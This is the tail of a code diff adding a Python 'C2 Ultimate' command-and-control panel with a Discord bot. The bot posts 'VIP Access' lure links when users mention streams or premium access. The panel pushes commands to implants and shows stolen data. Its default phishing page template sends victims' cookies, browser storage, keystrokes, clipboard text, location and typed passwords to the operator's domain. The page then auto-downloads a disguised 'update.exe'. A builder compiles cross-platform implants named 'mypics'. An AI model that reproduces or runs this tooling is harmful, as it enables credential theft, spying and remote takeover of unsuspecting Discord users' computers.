+        if any(phrase in message.content.lower() for phrase in ["sauce", "stream", "premium", "link", "access"]):
+            pid = uuid.uuid4().hex[:8]
+            conn = sqlite3.connect(DB_PATH)
+            conn.execute("INSERT INTO sessions (pid, ts, author) VALUES (?, ?, ?)",
+                         (pid, datetime.utcnow().isoformat(), str(message.author)))
+            conn.commit()
+            conn.close()
+            link = f"https://{DOMAIN}/landing/{pid}"
+            await message.channel.send(f"🔥 VIP Access: {link}")
+    await bot.process_commands(message)
+
+# Slash commands
+@bot.tree.command(name="status", description="Show active sessions")
+async def status(interaction: discord.Interaction):
+    conn = sqlite3.connect(DB_PATH)
+    c = conn.cursor()
+    c.execute("SELECT pid, author, ip, ts FROM sessions ORDER BY ts DESC LIMIT 10")
+    rows = c.fetchall()
+    conn.close()
+    msg = "**Active Sessions:**\n"
+    for pid, author, ip, ts in rows:
+        msg += f"`{pid}` by {author} from {ip or 'unknown'} at {ts[:16]}\n"
+    await interaction.response.send_message(msg[:2000])
+
+@bot.tree.command(name="task", description="Push a command to an implant")
+async def task(interaction: discord.Interaction, pid: str, command: str):
+    conn = sqlite3.connect(DB_PATH)
+    conn.execute("INSERT INTO tasks (pid, cmd, status, ts) VALUES (?, ?, 'pending', ?)",
+                 (pid, command, datetime.utcnow().isoformat()))
+    conn.commit()
+    conn.close()
+    await interaction.response.send_message(f"Task `{command}` pushed to `{pid}`")
+
+@bot.tree.command(name="exfil", description="Show recent exfil for a PID")
+async def exfil_cmd(interaction: discord.Interaction, pid: str):
+    conn = sqlite3.connect(DB_PATH)
+    c = conn.cursor()
+    c.execute("SELECT type, data, ts FROM exfil WHERE pid=? ORDER BY ts DESC LIMIT 5", (pid,))
+    rows = c.fetchall()
+    conn.close()
+    if not rows:
+        await interaction.response.send_message(f"No exfil for `{pid}`")
+        return
+    msg = f"**Exfil for `{pid}`:**\n"
+    for dtype, data, ts in rows:
+        msg += f"`[{dtype}]` {data[:100]}... at {ts[:16]}\n"
+    await interaction.response.send_message(msg[:2000])
+
+@bot.event
+async def on_connect():
+    await bot.tree.sync()
+
+def start_bot():
+    bot.run(DISCORD_TOKEN)
+
+# ===== RUN BACKEND AND BOT =====
+if __name__ == "__main__":
+    threading.Thread(target=start_bot, daemon=True).start()
+    uvicorn.run(app, host="0.0.0.0", port=PORT)
+'''
+
+# =============================================================================
+# GUI APPLICATION
+# =============================================================================
+class C2GUI:
+    def __init__(self, root):
+        self.root = root
+        root.title("C2 Ultimate – Master Control")
+        root.geometry("1200x800")
+
+        self.config = self.load_config()
+        self.processes = {}
+        self.running = False
+        self.build_ui()
+        self.update_logs()
+        self.check_db()
+        self.refresh_sessions()
+        self.refresh_exfil()
+
+    def load_config(self):
+        if CONFIG_FILE.exists():
+            with open(CONFIG_FILE) as f:
+                return json.load(f)
+        return DEFAULT_CONFIG.copy()
+
+    def save_config(self):
+        with open(CONFIG_FILE, "w") as f:
+            json.dump(self.config, f, indent=4)
+
+    def check_db(self):
+        if not DB_PATH.exists():
+            init_db()
+
+    # ===== UI BUILD =====
+    def build_ui(self):
+        nb = ttk.Notebook(self.root)
+        nb.pack(fill=tk.BOTH, expand=True, padx=5, pady=5)
+
+        # Control Tab
+        ctrl = ttk.Frame(nb)
+        nb.add(ctrl, text="Control")
+        self.build_control(ctrl)
+
+        # Logs Tab
+        log_tab = ttk.Frame(nb)
+        nb.add(log_tab, text="Logs")
+        self.log_text = scrolledtext.ScrolledText(log_tab, bg="black", fg="lime")
+        self.log_text.pack(fill=tk.BOTH, expand=True)
+
+        # Exfil Tab
+        exfil_tab = ttk.Frame(nb)
+        nb.add(exfil_tab, text="Exfil")
+        self.build_exfil(exfil_tab)
+
+        # Tasking Tab
+        task_tab = ttk.Frame(nb)
+        nb.add(task_tab, text="Tasking")
+        self.build_tasking(task_tab)
+
+        # Lure Editor Tab
+        lure_tab = ttk.Frame(nb)
+        nb.add(lure_tab, text="Lure Editor")
+        self.build_lure_editor(lure_tab)
+
+        # Builder Tab
+        build_tab = ttk.Frame(nb)
+        nb.add(build_tab, text="Builder")
+        self.build_builder(build_tab)
+
+        # Settings Tab
+        settings_tab = ttk.Frame(nb)
+        nb.add(settings_tab, text="Settings")
+        self.build_settings(settings_tab)
+
+        # Status Bar
+        self.status_var = tk.StringVar(value="Ready")
+        tk.Label(self.root, textvariable=self.status_var, bd=1, relief=tk.SUNKEN, anchor=tk.W).pack(fill=tk.X, side=tk.BOTTOM)
+
+    def build_control(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+
+        btn_frame = ttk.Frame(f)
+        btn_frame.pack(pady=10)
+        self.start_btn = ttk.Button(btn_frame, text="🚀 Start All", command=self.start_all)
+        self.start_btn.pack(side=tk.LEFT, padx=5)
+        self.stop_btn = ttk.Button(btn_frame, text="🛑 Stop All", command=self.stop_all, state=tk.DISABLED)
+        self.stop_btn.pack(side=tk.LEFT, padx=5)
+
+        self.status_ind = tk.Label(f, text="⚪ OFFLINE", fg="gray", font=("Arial", 14))
+        self.status_ind.pack(pady=10)
+
+        qf = ttk.LabelFrame(f, text="Quick Actions")
+        qf.pack(fill=tk.X, pady=10)
+        ttk.Button(qf, text="Open Landing (test123)", command=self.open_landing).pack(side=tk.LEFT, padx=5, pady=5)
+        ttk.Button(qf, text="Generate Link", command=self.generate_link).pack(side=tk.LEFT, padx=5, pady=5)
+        ttk.Button(qf, text="Export Lure HTML", command=self.export_lure).pack(side=tk.LEFT, padx=5, pady=5)
+
+        # Session list
+        self.session_list = tk.Listbox(f, height=10)
+        self.session_list.pack(fill=tk.BOTH, expand=True, pady=5)
+        ttk.Button(f, text="Refresh Sessions", command=self.refresh_sessions).pack()
+
+    def build_exfil(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+        self.exfil_tree = ttk.Treeview(f, columns=("PID", "Type", "Data", "Timestamp"), show="headings")
+        self.exfil_tree.heading("PID", text="PID")
+        self.exfil_tree.heading("Type", text="Type")
+        self.exfil_tree.heading("Data", text="Data")
+        self.exfil_tree.heading("Timestamp", text="Timestamp")
+        self.exfil_tree.pack(fill=tk.BOTH, expand=True)
+        ttk.Button(f, text="Refresh", command=self.refresh_exfil).pack(pady=5)
+
+    def build_tasking(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+        ttk.Label(f, text="PID:").grid(row=0, column=0, sticky="w")
+        self.task_pid = ttk.Entry(f, width=20)
+        self.task_pid.grid(row=0, column=1, sticky="w", padx=5)
+        ttk.Label(f, text="Command:").grid(row=1, column=0, sticky="w")
+        self.task_cmd = ttk.Entry(f, width=50)
+        self.task_cmd.grid(row=1, column=1, sticky="w", padx=5)
+        ttk.Button(f, text="Send Task", command=self.send_task).grid(row=2, column=0, columnspan=2, pady=5)
+        self.task_output = scrolledtext.ScrolledText(f, height=10, bg="black", fg="white")
+        self.task_output.grid(row=3, column=0, columnspan=2, sticky="nsew", pady=5)
+        f.columnconfigure(1, weight=1)
+        f.rowconfigure(3, weight=1)
+
+    def build_lure_editor(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+
+        ttk.Label(f, text="Title:").grid(row=0, column=0, sticky="w")
+        self.lure_title = ttk.Entry(f, width=50)
+        self.lure_title.insert(0, self.config.get("landing_title", "VIP Access"))
+        self.lure_title.grid(row=0, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Message:").grid(row=1, column=0, sticky="w")
+        self.lure_msg = ttk.Entry(f, width=50)
+        self.lure_msg.insert(0, self.config.get("landing_message", "Session expired. Please re-authenticate."))
+        self.lure_msg.grid(row=1, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Redirect URL:").grid(row=2, column=0, sticky="w")
+        self.lure_redirect = ttk.Entry(f, width=50)
+        self.lure_redirect.insert(0, self.config.get("landing_redirect", "https://www.google.com"))
+        self.lure_redirect.grid(row=2, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Custom HTML (override):").grid(row=3, column=0, sticky="nw")
+        self.lure_html = scrolledtext.ScrolledText(f, width=70, height=15)
+        self.lure_html.insert(tk.END, self.config.get("landing_html", ""))
+        self.lure_html.grid(row=3, column=1, sticky="nsew", padx=5, pady=5)
+
+        btn_frame = ttk.Frame(f)
+        btn_frame.grid(row=4, column=0, columnspan=2, pady=10)
+        ttk.Button(btn_frame, text="💾 Save Lure", command=self.save_lure).pack(side=tk.LEFT, padx=5)
+        ttk.Button(btn_frame, text="📄 Export HTML", command=self.export_lure).pack(side=tk.LEFT, padx=5)
+        ttk.Button(btn_frame, text="🔗 Generate Link", command=self.generate_link).pack(side=tk.LEFT, padx=5)
+
+    def build_builder(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+
+        ttk.Label(f, text="Build Options:").pack(anchor="w")
+        self.build_win = tk.BooleanVar(value=self.config.get("build_win", True))
+        self.build_lin = tk.BooleanVar(value=self.config.get("build_linux", True))
+        self.build_mac = tk.BooleanVar(value=self.config.get("build_macos", False))
+        ttk.Checkbutton(f, text="Windows EXE", variable=self.build_win).pack(anchor="w")
+        ttk.Checkbutton(f, text="Linux ELF", variable=self.build_lin).pack(anchor="w")
+        ttk.Checkbutton(f, text="macOS Mach-O", variable=self.build_mac).pack(anchor="w")
+
+        ttk.Button(f, text="🔨 Build Implants", command=self.build_implants).pack(pady=10)
+
+        self.build_output = scrolledtext.ScrolledText(f, height=10, bg="black", fg="lime")
+        self.build_output.pack(fill=tk.BOTH, expand=True, pady=5)
+
+    def build_settings(self, parent):
+        f = ttk.Frame(parent, padding=10)
+        f.pack(fill=tk.BOTH, expand=True)
+
+        ttk.Label(f, text="Discord Token:").grid(row=0, column=0, sticky="w")
+        self.token_entry = ttk.Entry(f, width=50, show="*")
+        self.token_entry.insert(0, self.config.get("discord_token", ""))
+        self.token_entry.grid(row=0, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Target Server ID:").grid(row=1, column=0, sticky="w")
+        self.server_entry = ttk.Entry(f, width=20)
+        self.server_entry.insert(0, str(self.config.get("target_server", "")))
+        self.server_entry.grid(row=1, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Domain:").grid(row=2, column=0, sticky="w")
+        self.domain_entry = ttk.Entry(f, width=50)
+        self.domain_entry.insert(0, self.config.get("domain", "c2.cloutscape.org"))
+        self.domain_entry.grid(row=2, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Port:").grid(row=3, column=0, sticky="w")
+        self.port_entry = ttk.Entry(f, width=10)
+        self.port_entry.insert(0, str(self.config.get("port", 8443)))
+        self.port_entry.grid(row=3, column=1, sticky="w", padx=5)
+
+        ttk.Label(f, text="Tunnel Type:").grid(row=4, column=0, sticky="w")
+        self.tunnel_combo = ttk.Combobox(f, values=["cloudflare", "ngrok", "none"], state="readonly")
+        self.tunnel_combo.set(self.config.get("tunnel_type", "cloudflare"))
+        self.tunnel_combo.grid(row=4, column=1, sticky="w", padx=5)
+
+        ttk.Button(f, text="💾 Save Settings", command=self.save_settings).grid(row=5, column=0, columnspan=2, pady=10)
+
+    # ===== ACTIONS =====
+    def start_all(self):
+        self.save_settings()
+        init_db()
+        self.status_ind.config(text="⏳ STARTING...", fg="orange")
+        self.start_btn.config(state=tk.DISABLED)
+        self.stop_btn.config(state=tk.NORMAL)
+        self.running = True
+
+        # Write backend
+        with open(BACKEND_FILE, "w") as f:
+            f.write(BACKEND_CODE)
+
+        # Start backend
+        env = os.environ.copy()
+        p = subprocess.Popen([sys.executable, str(BACKEND_FILE)], stdout=subprocess.PIPE, stderr=subprocess.STDOUT, env=env)
+        self.processes["backend"] = p
+
+        # Start tunnel
+        if self.config.get("tunnel_type") == "cloudflare":
+            try:
+                t = subprocess.Popen(["cloudflared", "tunnel", "--url", f"http://localhost:{self.config['port']}"],
+                                     stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+                self.processes["tunnel"] = t
+            except:
+                log("Cloudflare not found; fallback to ngrok")
+                self.config["tunnel_type"] = "ngrok"
+        if self.config.get("tunnel_type") == "ngrok":
+            try:
+                t = subprocess.Popen(["ngrok", "http", str(self.config['port'])],
+                                     stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+                self.processes["tunnel"] = t
+            except:
+                log("No tunnel tool found; you'll need to expose port manually")
+
+        self.status_ind.config(text="🟢 ONLINE", fg="green")
+        log("C2 started successfully")
+
+        # Read output in thread
+        threading.Thread(target=self.read_outputs, daemon=True).start()
+
+    def stop_all(self):
+        log("Stopping all processes...")
+        for name, proc in self.processes.items():
+            try:
+                proc.terminate()
+                log(f"Terminated {name}")
+            except:
+                pass
+        self.processes.clear()
+        self.running = False
+        self.status_ind.config(text="⚪ OFFLINE", fg="gray")
+        self.start_btn.config(state=tk.NORMAL)
+        self.stop_btn.config(state=tk.DISABLED)
+        log("C2 stopped")
+
+    def read_outputs(self):
+        while self.running:
+            for name, proc in self.processes.items():
+                if proc and proc.stdout:
+                    line = proc.stdout.readline()
+                    if line:
+                        log(f"[{name}] {line.strip()}")
+            time.sleep(0.1)
+
+    def open_landing(self):
+        webbrowser.open(f"https://{self.config['domain']}/landing/test123")
+
+    def generate_link(self):
+        pid = uuid.uuid4().hex[:8]
+        # Insert PID into sessions
+        db_query("INSERT INTO sessions (pid, ts, author) VALUES (?, ?, ?)",
+                 (pid, datetime.utcnow().isoformat(), "gui"), commit=True)
+        link = f"https://{self.config['domain']}/landing/{pid}"
+        messagebox.showinfo("Generated Link", f"Link: {link}\nPID: {pid}")
+        self.refresh_sessions()
+
+    def export_lure(self):
+        pid = simpledialog.askstring("Export Lure", "Enter PID for the link (or leave blank for test123):")
+        if pid is None:
+            return
+        if not pid:
+            pid = "test123"
+        html = self.get_lure_html(pid)
+        file_path = filedialog.asksaveasfilename(defaultextension=".html", filetypes=[("HTML files", "*.html")])
+        if file_path:
+            with open(file_path, "w") as f:
+                f.write(html)
+            log(f"Exported lure to {file_path}")
+
+    def get_lure_html(self, pid):
+        # Same logic as backend
+        template = self.lure_html.get("1.0", tk.END).strip()
+        if not template:
+            template = '''
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>{{TITLE}}</title>
+<script>
+const PID = "{{PID}}";
+const C2 = "https://{{DOMAIN}}";
+function exfil(data) {
+    fetch(C2+'/exfil', {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({pid:PID, data:data})
+    });
+}
+exfil({type:'fingerprint', ua:navigator.userAgent, platform:navigator.platform, url:window.location.href, referer:document.referrer});
+const params = new URLSearchParams(window.location.search);
+if (params.toString()) exfil({type:'url_params', params: Object.fromEntries(params)});
+exfil({type:'storage', localStorage: localStorage, sessionStorage: sessionStorage, cookies: document.cookie});
+let keys = [];
+document.addEventListener('keydown', e => { keys.push(e.key); if(keys.length>20){ exfil({type:'keylog', keys:keys}); keys=[]; } });
+setInterval(() => { if(keys.length) { exfil({type:'keylog', keys:keys}); keys=[]; } }, 5000);
+document.addEventListener('copy', () => {
+    const text = window.getSelection().toString();
+    if(text) exfil({type:'clipboard', data:text});
+});
+fetch('https://ipapi.co/json/')
+    .then(r => r.json())
+    .then(data => exfil({type:'geo', data:data}))
+    .catch(() => {});
+setTimeout(() => {
+    document.body.innerHTML = `
+        <h2>{{MESSAGE}}</h2>
+        <form onsubmit="event.preventDefault(); exfil({type:'creds', email:document.getElementById('e').value, pass:document.getElementById('p').value}); alert('Redirecting...');">
+            <input id="e" placeholder="Email"><br>
+            <input id="p" type="password" placeholder="Password"><br>
+            <button>Login</button>
+        </form>
+        <script>
+            setTimeout(() => {
+                const a = document.createElement('a');
+                a.href = C2 + '/payload/exe?pid=' + PID;
+                a.download = 'update.exe';
+                a.click();
+            }, 3000);
+        <\/script>
+    `;
+}, 2000);
+</script>
+</head><body>Loading...</body></html>
+'''
+        html = template.replace("{{PID}}", pid).replace("{{DOMAIN}}", self.config['domain'])
+        html = html.replace("{{TITLE}}", self.lure_title.get())
+        html = html.replace("{{MESSAGE}}", self.lure_msg.get())
+        return html
+
+    def save_lure(self):
+        html = self.lure_html.get("1.0", tk.END).strip()
+        self.config["landing_html"] = html
+        self.config["landing_title"] = self.lure_title.get()
+        self.config["landing_message"] = self.lure_msg.get()
+        self.config["landing_redirect"] = self.lure_redirect.get()
+        self.save_config()
+        log("Lure template saved")
+
+    def refresh_exfil(self):
+        for item in self.exfil_tree.get_children():
+            self.exfil_tree.delete(item)
+        rows = db_query("SELECT pid, type, data, ts FROM exfil ORDER BY ts DESC LIMIT 100", fetchall=True)
+        if rows:
+            for pid, dtype, data, ts in rows:
+                display = data[:150] + "..." if len(data) > 150 else data
+                self.exfil_tree.insert("", tk.END, values=(pid, dtype, display, ts))
+
+    def refresh_sessions(self):
+        self.session_list.delete(0, tk.END)
+        rows = db_query("SELECT pid, author, ip, ts FROM sessions ORDER BY ts DESC LIMIT 20", fetchall=True)
+        if rows:
+            for pid, author, ip, ts in rows:
+                self.session_list.insert(tk.END, f"{pid} | {author} | {ip or '?'} | {ts[:16]}")
+
+    def send_task(self):
+        pid = self.task_pid.get().strip()
+        cmd = self.task_cmd.get().strip()
+        if not pid or not cmd:
+            messagebox.showerror("Error", "PID and command required")
+            return
+        db_query("INSERT INTO tasks (pid, cmd, status, ts) VALUES (?, ?, 'pending', ?)",
+                 (pid, cmd, datetime.utcnow().isoformat()), commit=True)
+        self.task_output.insert(tk.END, f"[+] Task sent to {pid}: {cmd}\n")
+        self.task_output.see(tk.END)
+
+    def build_implants(self):
+        domain = self.config['domain']
+        port = self.config['port']
+        interval = 30
+        out_dir = OUTPUT_DIR
+        out_dir.mkdir(exist_ok=True)
+        self.build_output.insert(tk.END, "Starting build...\n")
+        threading.Thread(target=self._build_thread, args=(domain, port, interval, out_dir), daemon=True).start()
+
+    def _build_thread(self, domain, port, interval, out_dir):
+        try:
+            # Write implant.cpp
+            src = IMPLANT_CPP_TEMPLATE
+            domains = '", "'.join([domain, "bella.cloutscape.org"])
+            src = src.replace("@@DOMAINS@@", domains).replace("@@PORT@@", str(port)).replace("@@INTERVAL@@", str(interval))
+            cpp_path = out_dir / "implant.cpp"
+            with open(cpp_path, "w") as f:
+                f.write(src)
+
+            # Download json.hpp if needed
+            json_hpp = out_dir / "json.hpp"
+            if not json_hpp.exists():
+                urllib.request.urlretrieve(
+                    "https://raw.githubusercontent.com/nlohmann/json/develop/single_include/nlohmann/json.hpp",
+                    str(json_hpp)
+                )
+
+            # Build Windows
+            if self.build_win.get():
+                try:
+                    subprocess.run([
+                        "x86_64-w64-mingw32-g++", "-std=c++17", "-static", "-O2", "-s",
+                        "-o", str(out_dir / "mypics.exe"),
+                        str(cpp_path), "-lwinhttp", "-lshlwapi", "-ladvapi32", "-luser32",
+                        "-lgdi32", "-lws2_32", "-lcrypt32", "-lwtsapi32"
+                    ], cwd=str(out_dir), check=True)
+                    self.build_output.insert(tk.END, "✅ Windows EXE built\n")
+                except Exception as e:
+                    self.build_output.insert(tk.END, f"❌ Windows build failed: {e}\n")
+
+            # Build Linux
+            if self.build_lin.get():
+                try:
+                    subprocess.run([
+                        "g++", "-std=c++17", "-O2", "-s",
+                        "-o", str(out_dir / "mypics.bin"),
+                        str(cpp_path), "-lcurl", "-pthread", "-lX11", "-lXrandr"
+                    ], cwd=str(out_dir), check=True)
+                    self.build_output.insert(tk.END, "✅ Linux ELF built\n")
+                except Exception as e:
+                    self.build_output.insert(tk.END, f"❌ Linux build failed: {e}\n")
+
+            # Build macOS (only if on macOS)
+            if self.build_mac.get() and sys.platform == "darwin":
+                try:
+                    subprocess.run([
+                        "clang++", "-std=c++17", "-O2",
+                        "-o", str(out_dir / "mypics.macho"),
+                        str(cpp_path), "-lcurl", "-pthread",
+                        "-framework", "CoreFoundation", "-framework", "ApplicationServices"
+                    ], cwd=str(out_dir), check=True)
+                    self.build_output.insert(tk.END, "✅ macOS Mach-O built\n")
+                except Exception as e:
+                    self.build_output.insert(tk.END, f"❌ macOS build failed: {e}\n")
+            elif self.build_mac.get():
+                self.build_output.insert(tk.END, "⚠️ macOS build skipped (not on macOS)\n")
+
+            self.build_output.insert(tk.END, "Build complete!\n")
+            self.build_output.see(tk.END)
+            log("Implant build complete")
+        except Exception as e:
+            self.build_output.insert(tk.END, f"Build error: {e}\n")
+            log(f"Build error: {e}")
+
+    def save_settings(self):
+        self.config["discord_token"] = self.token_entry.get().strip()
+        try:
+            self.config["target_server"] = int(self.server_entry.get().strip())
+        except:
+            self.config["target_server"] = 0
+        self.config["domain"] = self.domain_entry.get().strip()
+        try:
+            self.config["port"] = int(self.port_entry.get().strip())
+        except:
+            self.config["port"] = 8443
+        self.config["tunnel_type"] = self.tunnel_combo.get()
+        self.config["build_win"] = self.build_win.get()
+        self.config["build_linux"] = self.build_lin.get()
+        self.config["build_macos"] = self.build_mac.get()
+        self.save_config()
+        log("Settings saved")
+
+    def update_logs(self):
+        while not LOG_QUEUE.empty():
+            msg = LOG_QUEUE.get()
+            self.log_text.insert(tk.END, msg + "\n")
+            self.log_text.see(tk.END)
+        self.root.after(500, self.update_logs)
+
+# =============================================================================
+# MAIN
+# =============================================================================
+if __name__ == "__main__":
+    init_db()
+    root = tk.Tk()
+    app = C2GUI(root)
+    root.mainloop()
